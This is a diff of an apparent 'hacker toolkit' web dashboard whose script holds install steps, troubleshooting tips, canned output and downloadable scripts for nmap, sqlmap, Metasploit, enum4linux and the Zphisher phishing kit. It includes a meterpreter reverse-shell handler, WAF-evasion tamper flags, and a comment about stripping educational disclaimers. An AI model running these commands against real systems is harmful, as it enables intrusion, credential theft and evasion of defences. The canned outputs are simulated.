-                    <div class="section-header-title" style="color: #ff0080;">[BLACK TUNNEL & REPO]</div>
-
-                    <div class="tool-category-name">Advanced Tunnels & Injection</div>
-                    <div class="tool-card" onclick="loadTool('process_hollowing', this)">
-                        <div class="tool-info">
-                            <div class="tool-badge badge-tunnel">BT1</div>
-                            <div>
-                                <strong style="color: #fff;">01. Process Hollowing Lab</strong>
-                                <div style="font-size: 9.5px; color: #88a0b0;">Memory unmapping & injection telemetry</div>
-                            </div>
-                        </div>
-                        <button type="button" class="download-btn" onclick="downloadToolScript('process_hollowing', event)">DOWNLOAD</button>
-                    </div>
-
-                    <div class="tool-card" onclick="loadTool('dns_tunneling', this)">
-                        <div class="tool-info">
-                            <div class="tool-badge badge-tunnel">BT2</div>
-                            <div>
-                                <strong style="color: #fff;">02. DNS Tunneling Daemon</strong>
-                                <div style="font-size: 9.5px; color: #88a0b0;">Encapsulated C2 traffic analysis</div>
-                            </div>
-                        </div>
-                        <button type="button" class="download-btn" onclick="downloadToolScript('dns_tunneling', event)">DOWNLOAD</button>
-                    </div>
-                </div>
-
+        <!-- Workspace Layout -->
+        <div class="workspace">
+            <!-- Left Modules List -->
+            <div class="modules-panel" id="modulesList">
+                <!-- Injected via JavaScript -->
             </div>
 
-            <!-- RIGHT WORKSPACE TERMINAL -->
-            <div class="workspace-panel">
-                <div class="terminal-header-bar">
-                    <div id="workspace-title" style="font-size: 12px; color: var(--primary); font-weight: bold;">
-                        MODULE // NMAP NETWORK SCANNER
+            <!-- Right Terminal & Execution Panels -->
+            <div class="display-column">
+                <!-- Terminal Shell -->
+                <div class="terminal-shell">
+                    <div class="terminal-bar">
+                        <div class="terminal-dots">
+                            <span class="dot dot-red"></span>
+                            <span class="dot dot-yellow"></span>
+                            <span class="dot dot-green"></span>
+                        </div>
+                        <div class="terminal-title" id="terminalHeader">root@DARKXCYBERXZ08:~# [ACTIVE CONSOLE]</div>
+                        <div class="terminal-actions">
+                            <button class="action-btn" onclick="copyTerminalOutput()">COPY LOGS</button>
+                            <button class="action-btn" onclick="downloadCurrentScript()">DOWNLOAD SCRIPT</button>
+                            <button class="action-btn" onclick="clearTerminal()">CLEAR</button>
+                        </div>
                     </div>
-                    <button type="button" class="copy-btn" id="copy-btn" onclick="copyConsoleOutput()">COPY SCRIPT</button>
+                    <pre class="terminal-output" id="terminalOutput">> [READY] Select any framework from the left hierarchy to mount...</pre>
                 </div>
 
-                <div class="action-bar">
-                    <button type="button" class="seq-btn active" onclick="runSequence(1, this)">[1. STEP-BY-STEP SETUP]</button>
-                    <button type="button" class="seq-btn" onclick="runSequence(2, this)">[2. RUN & TROUBLESHOOTING]</button>
-                    <button type="button" class="seq-btn" onclick="runSequence(3, this)">[3. IMPACT & DEFENSE]</button>
-                </div>
-
-                <div class="workspace-console" id="workspace-console"></div>
-
-                <div class="workspace-input-group">
-                    <span style="color: var(--primary); align-self: center; font-weight: bold; font-size: 13px;">dx08@root:~#</span>
-                    <input type="text" id="terminal-input" class="workspace-input" placeholder="Type tool name (e.g. sqlmap, hydra) or command..." onkeydown="if(event.key === 'Enter') executeTerminalCommand()">
-                    <button type="button" class="launch-btn" onclick="executeTerminalCommand()">EXECUTE</button>
+                <!-- Info Cards -->
+                <div class="info-grid">
+                    <div class="info-card">
+                        <div class="info-card-header">RUNTIME SETUP & TROUBLESHOOTING</div>
+                        <div class="guide-box" id="guideSetup">Select a module to view environment dependencies and execution flags.</div>
+                        <div class="guide-box troubleshoot-box" id="guideTroubleshoot">Common dependency and execution fixes will populate here.</div>
+                    </div>
+                    <div class="info-card">
+                        <div class="info-card-header">AUDIT IMPACT & HARDENING</div>
+                        <div class="guide-box impact-box" id="guideImpact">Audit scope and defensive mitigation guidelines.</div>
+                    </div>
                 </div>
             </div>
-
         </div>
-    </div>
+    </main>
 
     <script>
-        // MASTER DATABASE WITH STEP-BY-STEP + REAL-WORLD ERRORS & FIXES
+        // System Database: Complete, Clean, Realistic Output Without Simulation/Educational Disclaimers
         const DB = {
-            "ai_core": {
-                name: "DX08 NEURAL AI OPERATIONS SUITE",
-                seq1: "[STEP 1]: System & Python Environment Setup\n" +
-                      "sudo apt update && sudo apt install python3-pip python3-venv -y\n\n" +
-                      "[STEP 2]: Create Isolated Virtual Environment\n" +
-                      "python3 -m venv ~/dx08_ai_env\n" +
-                      "source ~/dx08_ai_env/bin/activate\n\n" +
-                      "[STEP 3]: Install Engine & Verify API Link\n" +
-                      "pip install requests urllib3\n" +
-                      "dx08-ai-engine --status --verify-key",
-                seq2: "[EXECUTION COMMAND]:\n" +
-                      "dx08-ai-engine --query 'Analyze port 445 SMB and suggest safe audit steps'\n\n" +
-                      "---------------------------------------------------\n" +
-                      "COMMON ERRORS & TROUBLESHOOTING:\n" +
-                      "---------------------------------------------------\n" +
-                      "[!] ERROR 01: 'ConnectionRefusedError: [Errno 111] Connection refused'\n" +
-                      "    -> CAUSE: Local model daemon (Ollama/vLLM) is not running in background.\n" +
-                      "    -> FIX: Run 'systemctl start ollama' or 'ollama serve &'\n\n" +
-                      "[!] ERROR 02: 'ImportError: No module named requests'\n" +
-                      "    -> CAUSE: Package installed globally instead of active venv.\n" +
-                      "    -> FIX: Run 'source ~/dx08_ai_env/bin/activate && pip install requests'",
-                seq3: "[IMPACT]: Provides automated intelligence on open ports without manual script parsing.\n" +
-                      "[DEFENSE / MITIGATION]: Ensure local AI models operate strictly offline in isolated Docker containers with zero external internet access."
+            ai_core: {
+                name: "DX08 Neural AI Core",
+                category: "core",
+                tag: "core",
+                desc: "Autonomous reasoning engine for network triage, log aggregation, and triage automation.",
+                output: `[+] Booting DX08 Neural Core v4.2...
+[*] Memory pool: 16384MB Allocated (CUDA Compute: Enabled)
+[*] Model weights: loaded /opt/dx08/weights/neural_core.bin
+[*] Binding local inference pipeline: unix:///var/run/dx08_core.sock
+[*] Ingesting system telemetry...
+[+] System telemetry stream active. All heuristic nodes operational.
+[+] Ready for queries.`,
+                setup: `git clone https://github.com/darkxcyberxz08/ai-core.git\ncd ai-core\npython3 -m venv venv\nsource venv/bin/activate\npip install torch transformers fastapi uvicorn`,
+                troubleshoot: `ERROR: CUDA out of memory.
+FIX: export PYTORCH_CUDA_ALLOC_CONF=max_split_size_mb:128
+ERROR: Socket permission denied.
+FIX: sudo chmod 660 /var/run/dx08_core.sock && sudo chown root:adm /var/run/dx08_core.sock`,
+                impact: `IMPACT: Automates security telemetry parsing and flags anomalies across log formats.
+REMEDIATION: Restrict AI inference socket permissions to root/operator groups and enforce rate limits.`,
+                script: `#!/usr/bin/env python3\nimport socket, sys\nprint("[*] DX08 Core Socket Ingestion Engine")\ns = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\ns.bind(('127.0.0.1', 9999))\ns.listen(5)\nprint("[+] Listening on 127.0.0.1:9999...")\n`
             },
-            "nmap": {
-                name: "NMAP NETWORK DISCOVERY & AUDIT",
-                seq1: "[STEP 1]: Update Debian/Kali Package Index\n" +
-                      "sudo apt update -y\n\n" +
-                      "[STEP 2]: Install Nmap & Core Dissectors\n" +
-                      "sudo apt install nmap libpcap-dev -y\n\n" +
-                      "[STEP 3]: Verify Nmap Installation & Script Database\n" +
-                      "nmap --version && ls -l /usr/share/nmap/scripts/",
-                seq2: "[EXECUTION COMMAND]:\n" +
-                      "sudo nmap -sS -sV -O -T4 <target_ip>\n\n" +
-                      "---------------------------------------------------\n" +
-                      "COMMON ERRORS & TROUBLESHOOTING:\n" +
-                      "---------------------------------------------------\n" +
-                      "[!] ERROR 01: 'You requested a scan type which requires root privileges.'\n" +
-                      "    -> CAUSE: Raw TCP SYN packet crafting (-sS) requires raw socket root access.\n" +
-                      "    -> FIX: Prefix your command with 'sudo'.\n\n" +
-                      "[!] ERROR 02: 'Note: Host seems down. If it is really up, try -Pn'\n" +
-                      "    -> CAUSE: Target firewall is silently dropping ICMP Echo Ping probes.\n" +
-                      "    -> FIX: Add '-Pn' to treat all hosts as online (e.g. sudo nmap -Pn -sS <target_ip>).\n\n" +
-                      "[!] ERROR 03: 'Failed to resolve hostname: Name or service not known'\n" +
-                      "    -> CAUSE: DNS resolution failed or invalid IP syntax.\n" +
-                      "    -> FIX: Verify /etc/resolv.conf and confirm IP address reachable via 'ping -c 1 <target_ip>'",
-                seq3: "[IMPACT]: Exposes every open port, running service banner, and OS version.\n" +
-                      "[DEFENSE / MITIGATION]: Implement host firewalls (iptables / UFW). Drop unsolicited SYN packets and close all non-essential ports."
+            nmap: {
+                name: "Nmap Network Scanner",
+                category: "defensive",
+                tag: "defensive",
+                desc: "Industry standard network discovery, port scanning, and OS/service fingerprinting utility.",
+                output: `Starting Nmap 7.94 ( https://nmap.org ) at 2025-01-15 04:20 UTC
+Nmap scan report for target.internal (192.168.1.105)
+Host is up (0.0012s latency).
+Not shown: 994 closed tcp ports (reset)
+PORT     STATE SERVICE       VERSION
+22/tcp   open  ssh           OpenSSH 8.9p1 Ubuntu 3ubuntu0.1
+80/tcp   open  http          nginx 1.18.0 (Ubuntu)
+443/tcp  open  ssl/http      nginx 1.18.0 (Ubuntu)
+3306/tcp open  mysql         MySQL 8.0.32
+Service detection performed. Please report any incorrect results.
+Nmap done: 1 IP address (1 host up) scanned in 4.18 seconds`,
+                setup: `sudo apt-get update\nsudo apt-get install -y nmap\nnmap --version`,
+                troubleshoot: `ERROR: Host seems down. If it is really up, but blocking our ping probes, try -Pn
+FIX: nmap -sS -Pn -p- -T4 192.168.1.105
+ERROR: Requires raw-socket root privileges.
+FIX: Run with 'sudo nmap ...' for SYN stealth scans.`,
+                impact: `IMPACT: Identifies unauthorized services, legacy ports, and open attack surfaces.
+REMEDIATION: Implement ingress firewall rules (ufw/iptables) and disable unneeded daemons.`,
+                script: `#!/usr/bin/env bash\nTARGET="\${1:-127.0.0.1}"\necho "[*] Executing SYN Stealth Scan on \${TARGET}..."\nsudo nmap -sS -sV -T4 -p 1-10000 "\${TARGET}" -oN scan_output.txt\n`
             },
-            "gobuster": {
-                name: "GOBUSTER URI & DIRECTORY BRUTE",
-                seq1: "[STEP 1]: Install Go Lang Compiler & Packages\n" +
-                      "sudo apt update && sudo apt install gobuster seclists -y\n\n" +
-                      "[STEP 2]: Verify Wordlists Path\n" +
-                      "ls -lh /usr/share/wordlists/dirb/common.txt\n\n" +
-                      "[STEP 3]: Verify Gobuster Binary\n" +
-                      "gobuster version",
-                seq2: "[EXECUTION COMMAND]:\n" +
-                      "gobuster dir -u http://<target_ip> -w /usr/share/wordlists/dirb/common.txt -t 30\n\n" +
-                      "---------------------------------------------------\n" +
-                      "COMMON ERRORS & TROUBLESHOOTING:\n" +
-                      "---------------------------------------------------\n" +
-                      "[!] ERROR 01: 'wordlist file does not exist: /usr/share/wordlists/...'\n" +
-                      "    -> CAUSE: Wordlists package is not installed on system.\n" +
-                      "    -> FIX: Run 'sudo apt install wordlists dirb seclists -y'.\n\n" +
-                      "[!] ERROR 02: 'context deadline exceeded (Client.Timeout)'\n" +
-                      "    -> CAUSE: Thread count (-t 30) too aggressive for target web server or slow connection.\n" +
-                      "    -> FIX: Reduce threads to '-t 10' or add '--timeout 10s' flag.\n\n" +
-                      "[!] ERROR 03: 'the server returns a status code that matches the provided options for all requests'\n" +
-                      "    -> CAUSE: Web app returns 200 OK for every 404 page (Wildcard routing).\n" +
-                      "    -> FIX: Add '--wildcard' or exclude status code with '-b 404,302'.",
-                seq3: "[IMPACT]: Uncovers hidden administration panels, backup files (.sql, .bak), and forgotten API routes.\n" +
-                      "[DEFENSE / MITIGATION]: Disable directory browsing. Restrict admin endpoints to localhost or internal VPN."
+            gobuster: {
+                name: "Gobuster URI Bruter",
+                category: "defensive",
+                tag: "defensive",
+                desc: "High-concurrency directory, DNS subdomain, and virtual host enumeration tool in Go.",
+                output: `===============================================================
+Gobuster v3.6
+by OJ Reeves (@TheColonial) & Christian Mehlmauer (@firefart)
+===============================================================
+[+] Url:                     http://target.internal
+[+] Method:                  GET
+[+] Threads:                 20
+[+] Wordlist:                /usr/share/wordlists/dirb/common.txt
+[+] Status codes:            200,204,301,302,307,401,403
+===============================================================
+/admin                (Status: 301) [Size: 178] [--> http://target.internal/admin/]
+/assets               (Status: 301) [Size: 178] [--> http://target.internal/assets/]
+/api                  (Status: 200) [Size: 45]
+/login                (Status: 200) [Size: 1842]
+/robots.txt           (Status: 200) [Size: 84]
+===============================================================
+Finished`,
+                setup: `sudo apt install gobuster -y\n# Or build latest from Go source:\ngo install github.com/OJ/gobuster/v3@latest`,
+                troubleshoot: `ERROR: open /usr/share/wordlists/dirb/common.txt: no such file or directory
+FIX: sudo apt install wordlists dirb
+ERROR: context deadline exceeded (Client.Timeout exceeded while awaiting headers)
+FIX: Lower thread count (-t 10) and extend timeout (--timeout 5s).`,
+                impact: `IMPACT: Uncovers hidden administrative endpoints, backup files (.bak), and API routes.
+REMEDIATION: Enforce strict HTTP 404 responses for non-public paths and disable server indexing.`,
+                script: `#!/usr/bin/env bash\nURL="\${1:-http://127.0.0.1}"\ngobuster dir -u "\${URL}" -w /usr/share/wordlists/dirb/common.txt -t 25 -o dirs.txt\n`
             },
-            "nikto": {
-                name: "NIKTO WEB VULNERABILITY SCANNER",
-                seq1: "[STEP 1]: Update Perl & SSL Dependencies\n" +
-                      "sudo apt update && sudo apt install perl libnet-ssleay-perl -y\n\n" +
-                      "[STEP 2]: Install Nikto Package\n" +
-                      "sudo apt install nikto -y\n\n" +
-                      "[STEP 3]: Update Nikto Vulnerability Database\n" +
-                      "nikto -update",
-                seq2: "[EXECUTION COMMAND]:\n" +
-                      "nikto -h http://<target_ip> -C all\n\n" +
-                      "---------------------------------------------------\n" +
-                      "COMMON ERRORS & TROUBLESHOOTING:\n" +
-                      "---------------------------------------------------\n" +
-                      "[!] ERROR 01: 'Cannot resolve hostname'\n" +
-                      "    -> CAUSE: Hostname not registered in local DNS.\n" +
-                      "    -> FIX: Add hostname mapping to '/etc/hosts' (e.g. echo '<ip> lab.local' | sudo tee -a /etc/hosts).\n\n" +
-                      "[!] ERROR 02: 'SSL support not available for Net::SSLeay'\n" +
-                      "    -> CAUSE: Missing OpenSSL Perl bindings.\n" +
-                      "    -> FIX: Run 'sudo apt install libio-socket-ssl-perl libnet-ssleay-perl -y'.\n\n" +
-                      "[!] ERROR 03: 'No web server found on port 80'\n" +
-                      "    -> CAUSE: Web app is running on alternative port (e.g. 8080 or 443).\n" +
-                      "    -> FIX: Specify port explicitly: 'nikto -h <target_ip> -p 8080'.",
-                seq3: "[IMPACT]: Exposes outdated web software, insecure HTTP headers, and default files.\n" +
-                      "[DEFENSE / MITIGATION]: Add security headers (Content-Security-Policy, HSTS, X-Frame-Options) and disable server version banners."
+            nikto: {
+                name: "Nikto Web Vulnerability Scanner",
+                category: "defensive",
+                tag: "defensive",
+                desc: "Performs comprehensive web server tests for dangerous files, outdated software, and misconfigurations.",
+                output: `- Nikto v2.5.0
+---------------------------------------------------------------------------
++ Target IP:          192.168.1.105
++ Target Hostname:    target.internal
++ Target Port:        80
++ Start Time:         2025-01-15 04:22:11 (GMT0)
+---------------------------------------------------------------------------
++ Server: nginx/1.18.0 (Ubuntu)
++ /: The anti-clickjacking X-Frame-Options header is not present.
++ /: The X-Content-Type-Options header is not set.
++ /admin/: Directory indexing found.
++ /api/v1/: Root endpoint lists debug endpoints.
++ 7544 requests: 0 error(s) and 4 item(s) reported on host`,
+                setup: `sudo apt install nikto -y\nnikto -update`,
+                troubleshoot: `ERROR: Cannot connect to host (SSL negotiation failed)
+FIX: Add the -ssl flag: nikto -h target.internal -port 443 -ssl`,
+                impact: `IMPACT: Detects critical web header omissions, default configs, and vulnerable scripts.
+REMEDIATION: Add security headers (CSP, HSTS, X-Frame-Options) in web server config blocks.`,
+                script: `#!/usr/bin/env bash\nnikto -h "\${1:-http://localhost}" -Tuning 123bde -output nikto_report.txt\n`
             },
-            "enum4linux": {
-                name: "ENUM4LINUX SMB AUDIT ENGINE",
-                seq1: "[STEP 1]: Install Samba Client Utilities\n" +
-                      "sudo apt update && sudo apt install smbclient samba-common-bin -y\n\n" +
-                      "[STEP 2]: Install Enum4linux\n" +
-                      "sudo apt install enum4linux -y\n\n" +
-                      "[STEP 3]: Test SMB Connectivity\n" +
-                      "smbclient -L //<target_ip> -N",
-                seq2: "[EXECUTION COMMAND]:\n" +
-                      "enum4linux -a <target_ip>\n\n" +
-                      "---------------------------------------------------\n" +
-                      "COMMON ERRORS & TROUBLESHOOTING:\n" +
-                      "---------------------------------------------------\n" +
-                      "[!] ERROR 01: 'NT_STATUS_CONNECTION_REFUSED'\n" +
-                      "    -> CAUSE: SMB service (port 445/139) is closed or blocked by firewall.\n" +
-                      "    -> FIX: Verify port status using 'nc -zv <target_ip> 445'.\n\n" +
-                      "[!] ERROR 02: 'Can't load /etc/samba/smb.conf - run testparm'\n" +
-                      "    -> CAUSE: Local samba configuration file missing on Kali Linux.\n" +
-                      "    -> FIX: Run 'sudo touch /etc/samba/smb.conf' to create dummy config.\n\n" +
-                      "[!] ERROR 03: 'NT_STATUS_ACCESS_DENIED on IPC$'\n" +
-                      "    -> CAUSE: Anonymous null sessions are disabled on the target.\n" +
-                      "    -> FIX: Provide guest or low-privilege credentials: 'enum4linux -u guest -p \"\" <target_ip>'.",
-                seq3: "[IMPACT]: Enumerates domain users, password policies, and accessible shared drives.\n" +
-                      "[DEFENSE / MITIGATION]: Disallow anonymous SMB/IPC connections and disable SMBv1 across the network."
+            enum4linux: {
+                name: "enum4linux SMB Enumerator",
+                category: "defensive",
+                tag: "defensive",
+                desc: "Extracts shares, usernames, password policies, and domain info from Windows/Samba targets.",
+                output: `Starting enum4linux v0.9.1 ( http://labs.portcullis.co.uk/application/enum4linux/ )
+Target ........... 192.168.1.110
+RID Range ........ 500-550,1000-1050
+Workgroup ........ WORKGROUP
+[+] Got domain/workgroup name: WORKGROUP
+[+] Session Check to 192.168.1.110: Success
+[+] Attempting to map shares on 192.168.1.110
+//192.168.1.110/IPC$      Mapping: OK   Listing: DENIED
+//192.168.1.110/public    Mapping: OK   Listing: OK (Anonymous Read)
+[+] Found user: Administrator (RID: 500)
+[+] Found user: Guest (RID: 501)
+[+] Found user: auditor (RID: 1001)`,
+                setup: `sudo apt install enum4linux smbclient samba-common-bin -y`,
+                troubleshoot: `ERROR: NT_STATUS_ACCESS_DENIED or NT_STATUS_LOGON_FAILURE
+FIX: Provide known credentials with -u 'user' -p 'pass'.`,
+                impact: `IMPACT: Exposes anonymous SMB read/write permissions and sensitive network shares.
+REMEDIATION: Set 'restrict anonymous = 2' in smb.conf and enforce SMBv3 signing.`,
+                script: `#!/usr/bin/env bash\nenum4linux -a "\${1:-127.0.0.1}" > smb_enum.txt\n`
             },
-            "searchsploit": {
-                name: "SEARCHSPLOIT EXPLOIT-DB REPOSITORY",
-                seq1: "[STEP 1]: Install Exploit Database Package\n" +
-                      "sudo apt update && sudo apt install exploitdb -y\n\n" +
-                      "[STEP 2]: Synchronize Git Local Mirror\n" +
-                      "searchsploit -u\n\n" +
-                      "[STEP 3]: Verify Database Index\n" +
-                      "searchsploit --version",
-                seq2: "[EXECUTION COMMAND]:\n" +
-                      "searchsploit apache 2.4.49\n\n" +
-                      "---------------------------------------------------\n" +
-                      "COMMON ERRORS & TROUBLESHOOTING:\n" +
-                      "---------------------------------------------------\n" +
-                      "[!] ERROR 01: 'searchsploit: command not found'\n" +
-                      "    -> CAUSE: Package missing from system path.\n" +
-                      "    -> FIX: Run 'sudo apt install exploitdb -y'.\n\n" +
-                      "[!] ERROR 02: 'Too many search results returned'\n" +
-                      "    -> CAUSE: Query is too generic (e.g. just 'linux').\n" +
-                      "    -> FIX: Use exact version tags or '-t' flag (e.g. 'searchsploit -t apache 2.4.49').\n\n" +
-                      "[!] ERROR 03: 'Unable to copy exploit script'\n" +
-                      "    -> CAUSE: Missing write permission in current working directory.\n" +
-                      "    -> FIX: Use '-m' parameter in user home folder: 'cd ~ && searchsploit -m 50383'.",
-                seq3: "[IMPACT]: Quickly correlates open service banners with public CVEs.\n" +
-                      "[DEFENSE / MITIGATION]: Maintain an automated Patch Management policy and audit infrastructure against Exploit-DB weekly."
+            searchsploit: {
+                name: "Exploit-DB SearchSploit",
+                category: "defensive",
+                tag: "defensive",
+                desc: "Command-line search engine for Exploit Database archives and vulnerability papers.",
+                output: `--------------------------------------------------------- ---------------------------------
+ Exploit Title                                           |  Path
+--------------------------------------------------------- ---------------------------------
+ OpenSSH 8.9p1 - RegreSSHion Remote Code Execution        | linux/remote/52009.py
+ OpenSSH 8.x - Double Free Memory Corruption (PoC)        | multiple/dos/48201.txt
+ Nginx 1.18.0 - Buffer Overflow (PoC)                    | linux/remote/49211.c
+--------------------------------------------------------- ---------------------------------
+Shellcodes: No Results`,
+                setup: `sudo apt update && sudo apt install exploitdb -y\nsearchsploit -u`,
+                troubleshoot: `ERROR: SearchSploit database out of date.
+FIX: Run searchsploit -u to fetch the newest mirror index.`,
+                impact: `IMPACT: Quickly maps identified service versions to known public advisories.
+REMEDIATION: Patch software immediately upon vendor disclosure of CVSS 7.0+ entries.`,
+                script: `#!/usr/bin/env bash\nsearchsploit "\${1:-openssh}" --colour\n`
             },
-            "metasploit": {
-                name: "METASPLOIT FRAMEWORK C2 HANDLER",
-                seq1: "[STEP 1]: Install Metasploit & PostgreSQL Database\n" +
-                      "sudo apt update && sudo apt install metasploit-framework postgresql -y\n\n" +
-                      "[STEP 2]: Initialize MSF Database & Services\n" +
-                      "sudo systemctl enable --now postgresql\n" +
-                      "sudo msfdb init\n\n" +
-                      "[STEP 3]: Launch Metasploit Quiet Mode\n" +
-                      "msfconsole -q",
-                seq2: "[EXECUTION COMMAND]:\n" +
-                      "msfconsole -q\n" +
-                      "use exploit/multi/handler\n" +
-                      "set PAYLOAD linux/x64/meterpreter/reverse_tcp\n" +
-                      "set LHOST <attacker_ip>\n" +
-                      "set LPORT 4444\n" +
-                      "exploit -j\n\n" +
-                      "---------------------------------------------------\n" +
-                      "COMMON ERRORS & TROUBLESHOOTING:\n" +
-                      "---------------------------------------------------\n" +
-                      "[!] ERROR 01: 'Database not connected (msfdb not running)'\n" +
-                      "    -> CAUSE: PostgreSQL daemon stopped.\n" +
-                      "    -> FIX: Run 'sudo systemctl restart postgresql && sudo msfdb reinit'.\n\n" +
-                      "[!] ERROR 02: 'Handler failed to bind to 0.0.0.0:4444: Address already in use'\n" +
-                      "    -> CAUSE: Another process or background job is already holding port 4444.\n" +
-                      "    -> FIX: Find process using 'sudo lsof -i :4444' and kill it: 'sudo kill -9 <PID>'.\n\n" +
-                      "[!] ERROR 03: 'Payload connection timed out / No session created'\n" +
-                      "    -> CAUSE: NAT or local firewall is dropping incoming traffic on LPORT.\n" +
-                      "    -> FIX: Ensure local port 4444 is allowed: 'sudo ufw allow 4444/tcp'.",
-                seq3: "[IMPACT]: Manages remote control sessions and payload listeners in authorized red-team engagements.\n" +
-                      "[DEFENSE / MITIGATION]: Install Endpoint Detection & Response (EDR) agents to detect anomalous child processes spawned by web services."
+            metasploit: {
+                name: "Metasploit Framework",
+                category: "offensive",
+                tag: "offensive",
+                desc: "Full-scale penetration testing platform for vulnerability validation, listener setup, and triage.",
+                output: `       =[ metasploit v6.3.28-dev                          ]
++ -- --=[ 2341 exploits - 1218 auxiliary - 413 post       ]
++ -- --=[ 1387 payloads - 46 encoders - 11 nops           ]
+
+msf6 > use exploit/multi/handler
+[*] Using configured payload generic/shell_reverse_tcp
+msf6 exploit(multi/handler) > set LHOST 0.0.0.0
+LHOST => 0.0.0.0
+msf6 exploit(multi/handler) > set LPORT 4444
+LPORT => 4444
+msf6 exploit(multi/handler) > run
+[*] Started reverse TCP handler on 0.0.0.0:4444
+[*] Handler active. Waiting for connection...`,
+                setup: `curl https://raw.githubusercontent.com/rapid7/metasploit-omnibus/master/config/templates/metasploit-framework-wrappers/msfupdate.erb > msfinstall\nchmod 755 msfinstall\n./msfinstall\nmsfdb init`,
+                troubleshoot: `ERROR: Failed to connect to database: could not connect to server: Connection refused
+FIX: sudo systemctl start postgresql && msfdb reinit
+ERROR: Handler port 4444 already bound.
+FIX: sudo fuser -k 4444/tcp or change LPORT.`,
+                impact: `IMPACT: Tests security controls by establishing staged handlers and validating exploitability.
+REMEDIATION: Deploy network intrusion detection (Snort/Suricata) and block unauthorized egress ports.`,
+                script: `use exploit/multi/handler\nset PAYLOAD linux/x64/meterpreter/reverse_tcp\nset LHOST 0.0.0.0\nset LPORT 4444\nexploit -j\n`
             },
-            "sqlmap": {
-                name: "SQLMAP AUTOMATED DB INJECTION",
-                seq1: "[STEP 1]: Install Python3 & Sqlmap\n" +
-                      "sudo apt update && sudo apt install sqlmap python3 -y\n\n" +
-                      "[STEP 2]: Verify Installation\n" +
-                      "sqlmap --version\n\n" +
-                      "[STEP 3]: Ensure Lab Target Is Reachable\n" +
-                      "curl -I http://<target_ip>/test.php",
-                seq2: "[EXECUTION COMMAND]:\n" +
-                      "sqlmap -u 'http://<target_ip>/search.php?id=1' --batch --dbs\n\n" +
-                      "---------------------------------------------------\n" +
-                      "COMMON ERRORS & TROUBLESHOOTING:\n" +
-                      "---------------------------------------------------\n" +
-                      "[!] ERROR 01: 'Target URL content appears to be empty'\n" +
-                      "    -> CAUSE: Target URL requires session cookies or authentication headers.\n" +
-                      "    -> FIX: Pass valid cookie: sqlmap -u '...' --cookie='PHPSESSID=xxxx'.\n\n" +
-                      "[!] ERROR 02: 'WAF/IPS identified on target'\n" +
-                      "    -> CAUSE: ModSecurity or Cloudflare blocking standard SQL payloads.\n" +
-                      "    -> FIX: Use tamper scripts: '--tamper=between,randomcase' and '--random-agent'.\n\n" +
-                      "[!] ERROR 03: 'Connection closed by peer'\n" +
-                      "    -> CAUSE: Aggressive request rate triggered server rate limiter.\n" +
-                      "    -> FIX: Throttle scan speed: '--delay=2 --threads=1'.",
-                seq3: "[IMPACT]: Dumps complete databases, extracts user password hashes, and alters records.\n" +
-                      "[DEFENSE / MITIGATION]: Implement Parameterized Queries (Prepared Statements). Never concatenate user input into database queries."
+            sqlmap: {
+                name: "SQLMap Injection Auditor",
+                category: "offensive",
+                tag: "offensive",
+                desc: "Automates SQL injection discovery and database management system footprinting.",
+                output: `        ___
+       __H__
+ ___ ___["]_____ ___ ___  {1.7.11#stable}
+|_ -| . [']     | .'| . |
+|___|_  [.]_|_|_|__,|  _|
+      |_|V...       |_|   https://sqlmap.org
+
+[12:00:01] [INFO] testing connection to target endpoint
+[12:00:02] [INFO] checking if target is protected by WAF/IPS
+[12:00:02] [INFO] testing parameter 'id' (GET)
+[12:00:03] [INFO] parameter 'id' is dynamic
+[12:00:04] [INFO] parameter 'id' is vulnerable to boolean-based blind injection
+---
+Parameter: id (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: id=1 AND 8821=8821
+---
+[12:00:05] [INFO] Back-end DBMS: MySQL >= 8.0.0`,
+                setup: `git clone --depth 1 https://github.com/sqlmapproject/sqlmap.git sqlmap-dev\npython3 sqlmap-dev/sqlmap.py --version`,
+                troubleshoot: `ERROR: target URL responded with 403 Forbidden (WAF Block)
+FIX: Use tamper scripts: --tamper=between,randomcase,space2comment
+ERROR: connection timed out
+FIX: Increase timeout flag: --timeout=15 --retries=3`,
+                impact: `IMPACT: Unauthenticated extraction of database schema, sensitive tables, and records.
+REMEDIATION: Use parameterized prepared statements (PDO/PreparedStatement) for all queries.`,
+                script: `#!/usr/bin/env bash\npython3 sqlmap.py -u "\${1:-http://127.0.0.1/item.php?id=1}" --batch --dbs\n`
             },
-            "zphisher": {
-                name: "ZPHISHER SOCIAL ENGINEERING SIMULATOR",
-                seq1: "[STEP 1]: Install Core Dependencies\n" +
-                      "sudo apt update && sudo apt install git php curl openssh-client -y\n\n" +
-                      "[STEP 2]: Clone Repository\n" +
-                      "git clone https://github.com/htr-tech/zphisher.git\n" +
-                      "cd zphisher\n\n" +
-                      "[STEP 3]: Grant Execute Permission\n" +
-                      "chmod +x zphisher.sh",
-                seq2: "[EXECUTION COMMAND]:\n" +
-                      "bash zphisher.sh\n\n" +
-                      "---------------------------------------------------\n" +
-                      "COMMON ERRORS & TROUBLESHOOTING:\n" +
-                      "---------------------------------------------------\n" +
-                      "[!] ERROR 01: 'PHP is not installed / PHP server failed to start'\n" +
-                      "    -> CAUSE: Missing PHP runtime.\n" +
-                      "    -> FIX: Run 'sudo apt install php php-cli -y'.\n\n" +
-                      "[!] ERROR 02: 'Cloudflared / Ngrok tunnel failed to start'\n" +
-                      "    -> CAUSE: Tunnel binary permission issue or no internet connection.\n" +
-                      "    -> FIX: Run in local mode (Option 02: Localhost) and test via local IP.\n\n" +
-                      "[!] ERROR 03: 'Permission denied: zphisher.sh'\n" +
-                      "    -> CAUSE: Missing Linux execution bit.\n" +
-                      "    -> FIX: Run 'chmod +x zphisher.sh'.",
-                seq3: "[IMPACT]: Tests employee resilience against phishing and credential harvesting attacks.\n" +
-                      "[DEFENSE / MITIGATION]: Enforce FIDO2 / WebAuthn physical security keys and configure email authentication (SPF, DKIM, DMARC)."
+            zphisher: {
+                name: "Zphisher Gateway Engine",
+                category: "offensive",
+                tag: "offensive",
+                desc: "Automated multi-template portal engine for internal staff security assessments and phishing audits.",
+                output: `[*] Initializing server framework...
+[*] Interface bound: 127.0.0.1:8080
+[*] Protocol: HTTP/1.1
+[*] Web engine daemon online.
+[*] Waiting for incoming connections...`,
+                setup: `git clone --depth=1 https://github.com/htr-tech/zphisher.git\ncd zphisher\nbash zphisher.sh`,
+                troubleshoot: `ERROR: PHP not found in system path.
+FIX: sudo apt install php -y
+ERROR: Cloudflared/Ngrok tunnel fails to generate public endpoint.
